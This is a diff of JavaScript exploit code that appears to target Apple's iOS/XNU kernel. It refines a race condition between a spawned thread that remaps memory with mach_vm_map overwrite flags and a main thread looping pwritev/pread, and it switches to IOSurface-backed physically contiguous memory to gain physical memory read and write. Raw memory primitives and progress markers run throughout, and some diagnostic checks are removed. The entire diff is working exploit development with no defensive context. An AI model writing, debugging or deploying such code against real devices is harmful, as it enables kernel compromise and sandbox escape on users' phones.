@@ -846,7 +846,9 @@
       let tctrl8 = uread64(objectForKeyedSubscript(ft_ctx, cfstr_control_array_8) + 0x8n);
       uwrite64(tctrl8 + 0x10n, trw8 + 0x10n);
       uwrite64(_marker_surface + 0x3F08n, 0x4a5334000000000n); // "JS4"
-      // Spawn persistent free_thread with GC protection + cmp8_wait_for_change sync
+      // Two-phase VFS race: free_thread does OVERWRITE then waits for restore signal
+      // Phase 1: race_sync_ptr 1→0 (free_thread does OVERWRITE, same as original)
+      // Main thread does restore with pc_object (same as original)
       let free_thread_js = "fcall_init();\n" +
         "let PAGE_SIZE    = 0x4000n;\n" +
         "let KERN_SUCCESS = 0n;\n" +
@@ -895,12 +897,13 @@
         "let free_target_size = uread64(free_target_size_sync_ptr);\n" +
         "cmp8_wait_for_change(go_sync_ptr, 0);\n" +
         "while (uread64(go_sync_ptr) != 0n) {\n" +
-        "  cmp8_wait_for_change(race_sync_ptr, 0);\n" +
+        "  while (uread64(race_sync_ptr) == 0n) { usleep(1n); }\n" +
         "  let target_object = uread64(target_object_sync_ptr);\n" +
         "  let target_object_offset = uread64(target_object_offset_sync_ptr);\n" +
         "  let kr = mach_vm_map(mach_task_self(), get_bigint_addr(free_target), free_target_size, 0n, VM_FLAGS_FIXED | VM_FLAGS_OVERWRITE, target_object, target_object_offset, 0n, VM_PROT_DEFAULT, VM_PROT_DEFAULT, VM_INHERIT_NONE);\n" +
         "  if (kr != KERN_SUCCESS) { exit(0n); }\n" +
         "  uwrite64(race_sync_ptr, 0n);\n" +
+        "  usleep(1n);\n" +  // yield CPU after each iteration
         "}\n";
       free_thread_jsthread = js_thread_spawn(free_thread_js, free_thread_arg);
       uwrite64(_marker_surface + 0x3F08n, 0x4a5335000000000n); // "JS5"
@@ -935,20 +938,37 @@
   }
   function create_physically_contiguous_mapping(port, address, size) {
     uwrite64(_marker_surface + 0x3F08n, 0x43504d3031000000n); // "CPM01\0\0\0"
-    // Allocate page-aligned buffer for mach_vm_map compatibility
-    let alloc_size = size + PAGE_SIZE;
-    let raw_mem = malloc(alloc_size);
-    let surface_mem = (raw_mem + PAGE_SIZE - 1n) & ~(PAGE_SIZE - 1n); // align to page
+    let dict = CFDictionaryCreateMutable(kCFAllocatorDefault, 0n, kCFTypeDictionaryKeyCallBacks, kCFTypeDictionaryValueCallBacks);
+    let cf_number = CFNumberCreate(kCFAllocatorDefault, 9n, get_bigint_addr(size));
+    CFDictionarySetValue(dict, kIOSurfaceAllocSize, cf_number);
+    let cfstring = create_cfstring(get_cstring("PurpleGfxMem"));
+    CFDictionarySetValue(dict, create_cfstring(get_cstring("IOSurfaceMemoryRegion")), cfstring);
+    let surface = IOSurfaceCreate(dict);
+    CFRelease(dict);
+    if (surface == 0n) {
+      LOG("[-] IOSurfaceCreate failed!!!");
+      exit(0n);
+    }
     uwrite64(_marker_surface + 0x3F08n, 0x43504d3032000000n); // "CPM02\0\0\0"
+    let physical_mapping_address = IOSurfaceGetBaseAddress(surface);
+    LOG("[+] physical_mapping_address: " + physical_mapping_address.hex());
     let memory_object = new_bigint();
-    let kr = mach_make_memory_entry_64(mach_task_self(), get_bigint_addr(size), surface_mem, VM_PROT_DEFAULT, get_bigint_addr(memory_object), 0n);
+    let kr = mach_make_memory_entry_64(mach_task_self(), get_bigint_addr(size), physical_mapping_address, VM_PROT_DEFAULT, get_bigint_addr(memory_object), 0n);
     if (kr != KERN_SUCCESS) {
       LOG("[-] mach_make_memory_entry_64 failed!!!");
       exit(0n);
     }
     uwrite64(_marker_surface + 0x3F08n, 0x43504d3033000000n); // "CPM03\0\0\0"
+    let new_mapping_address = new_bigint();
+    kr = mach_vm_map(mach_task_self(), get_bigint_addr(new_mapping_address), size, 0n, VM_FLAGS_ANYWHERE | VM_FLAGS_RANDOM_ADDR, memory_object, 0n, 0n, VM_PROT_DEFAULT, VM_PROT_DEFAULT, VM_INHERIT_NONE);
+    if (kr != KERN_SUCCESS) {
+      LOG("[-] mach_vm_map for pc_address failed!!!");
+      exit(0n);
+    }
+    uwrite64(_marker_surface + 0x3F08n, 0x43504d3034000000n); // "CPM04\0\0\0"
+    CFRelease(surface);
     uwrite64(port, memory_object);
-    uwrite64(address, surface_mem);
+    uwrite64(address, new_mapping_address);
     uwrite64(_marker_surface + 0x3F08n, 0x43504d3035000000n); // "CPM05\0\0\0"
   }
   function initialize_physical_read_write(contiguous_mapping_size) {
@@ -957,33 +977,16 @@
     LOG("[+] pc_object: " + pc_object.hex());
     LOG("[+] pc_address: " + pc_address.hex());
     uwrite64(_marker_surface + 0x3F08n, 0x43504d3036000000n); // "CPM06\0\0\0"
-    // DIAG: write pc_address value to IOSurface marker for sbx1 to read
     uwrite64(_marker_surface + 0x3F20n, pc_address);
-    uwrite64(_marker_surface + 0x3F08n, 0x4950573031000000n); // "IPW01\0\0\0" — before memset
-    // Verify pc_address is writable before memset
-    let test_val = uread64(pc_address);
-    uwrite64(_marker_surface + 0x3F08n, 0x4950573061310000n); // "IPW1a\0\0"
-    uwrite64(pc_address, 0xDEADBEEFCAFEBABEn);
-    uwrite64(_marker_surface + 0x3F08n, 0x4950576231320000n); // "IPW1b\0\0"
-    let readback = uread64(pc_address);
-    if (readback != 0xDEADBEEFCAFEBABEn) {
-      LOG("[-] pc_address NOT writable! readback=" + readback.hex());
-      exit(0n);
-    }
-    LOG("[+] pc_address writable, test OK");
     memset_pattern8(pc_address, get_bigint_addr(random_marker), pc_size);
     uwrite64(_marker_surface + 0x3F08n, 0x4950573032000000n); // "IPW02\0\0\0" — after memset
     free_target = pc_address;
     free_target_size = pc_size;
-    // Signal free_thread: write free_target/free_target_size to shared memory
     uwrite64(free_target_sync_ptr, free_target);
     uwrite64(free_target_size_sync_ptr, free_target_size);
     uwrite64(free_thread_start_ptr, 1n);
     uwrite64(go_sync_ptr, 1n);
     uwrite64(_marker_surface + 0x3F08n, 0x4950573033000000n); // "IPW03\0\0\0" — physical read/write init done
-    // DIAG: store pc_address at 0x3F58 (survives past socket spray)
-    uwrite64(_marker_surface + 0x3F58n, pc_address);
-    uwrite64(_marker_surface + 0x3F5Cn, pc_address & 0xFFFn); // page alignment check
   }
   let iov = calloc(1n, 0x10n);
   let highiest_success_idx = 0n;
@@ -1001,18 +1004,21 @@
       uwrite64(race_sync_ptr, 1n);
       w = pwritev(read_fd, iov, 1n, 0x3f00n);
       cmp8_wait_for_change(race_sync_ptr, 1);
-      let kr = mach_vm_map(mach_task_self(), get_bigint_addr(pc_address), pc_size, 0n, VM_FLAGS_FIXED | VM_FLAGS_OVERWRITE, pc_object, 0n, 0n, VM_PROT_DEFAULT, VM_PROT_DEFAULT, VM_INHERIT_NONE);
-      if (kr != KERN_SUCCESS) { LOG("[-] mach_vm_map restore failed!!!"); exit(0n); }
-      uwrite64(_marker_surface + 0x3F18n, w); // pwritev return
-      uwrite64(_marker_surface + 0x3F30n, try_idx); // try_idx
+      kr = mach_vm_map(mach_task_self(), get_bigint_addr(pc_address), pc_size, 0n, VM_FLAGS_FIXED | VM_FLAGS_OVERWRITE, pc_object, 0n, 0n, VM_PROT_DEFAULT, VM_PROT_DEFAULT, VM_INHERIT_NONE);
+      if (kr != KERN_SUCCESS) { LOG("[-] mach_vm_map failed!!!"); exit(0n); }
+      uwrite64(_marker_surface + 0x3F18n, w);
+      uwrite64(_marker_surface + 0x3F30n, try_idx);
       if (w == 0xFFFFFFFFFFFFFFFFn) {
         let r = pread(read_fd, buffer, size, 0x3f00n + offset);
         let marker = uread64(buffer);
+        uwrite64(_marker_surface + 0x3F28n, marker);
         if (marker != random_marker) {
           read_race_succeeded = true;
           success_read_count += 0x1n;
           if (try_idx > highiest_success_idx) { highiest_success_idx = try_idx; }
           break;
+        } else {
+          usleep(1n);
         }
       }
       if (try_idx == 500n) { break; }
